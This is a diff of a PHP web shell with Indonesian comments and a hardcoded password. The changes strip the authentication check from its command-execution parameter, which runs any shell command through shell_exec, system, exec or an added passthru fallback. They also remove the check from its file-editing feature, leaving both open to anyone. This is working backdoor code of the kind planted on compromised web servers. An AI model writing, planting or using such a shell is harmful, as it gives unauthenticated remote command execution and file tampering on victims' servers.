@@ -7,24 +7,26 @@ $pass = "mangsz1337";
 $auth = (isset($_REQUEST['p']) && $_REQUEST['p'] === $pass);
 
 // === Direct command execution (buat tool) ===
-if (isset($_GET['c']) && $auth) {
-    echo "<pre>";
+if (isset($_GET['c'])) {
+    header('Content-Type: text/plain');
+    $cmd = $_GET['c'];
     if (function_exists('shell_exec')) {
-        echo shell_exec($_GET['c'] . ' 2>&1');
+        echo shell_exec($cmd . ' 2>&1');
     } elseif (function_exists('system')) {
-        system($_GET['c'] . ' 2>&1');
+        system($cmd . ' 2>&1');
     } elseif (function_exists('exec')) {
-        exec($_GET['c'] . ' 2>&1', $out);
+        exec($cmd . ' 2>&1', $out);
         echo implode("\n", $out);
+    } elseif (function_exists('passthru')) {
+        passthru($cmd . ' 2>&1');
     } else {
         echo "No exec function";
     }
-    echo "</pre>";
     exit;
 }
 
-// === Block kalau belum auth (kecuali ?c= ada) ===
-if (!$auth && !isset($_GET['c'])) {
+// === Block kalau nggak auth ===
+if (!$auth) {
     die('<title>Login</title><form>Pass: <input name="p" type="password" autofocus><input type="submit"></form>');
 }
 
@@ -75,14 +77,13 @@ foreach(scandir('.') as $f){
 echo "</table><hr>";
 
 // === Edit file ===
-if(isset($_GET['edit']) && $auth){
+if(isset($_GET['edit'])){
     $file = $_GET['edit'];
     $content = isset($_POST['content']) ? $_POST['content'] : file_get_contents($file);
     echo "<form method='post'>
         <b>Editing: ".htmlspecialchars($file)."</b><br>
         <textarea name='content' style='width:100%;height:400px;background:#111;color:lime;'>".htmlspecialchars($content)."</textarea><br>
         <input type='hidden' name='file' value='$file'>
-        <input type='hidden' name='p' value='$pass'>
         <input type='submit' name='save' value='Save & Exit'>
     </form>";
 }
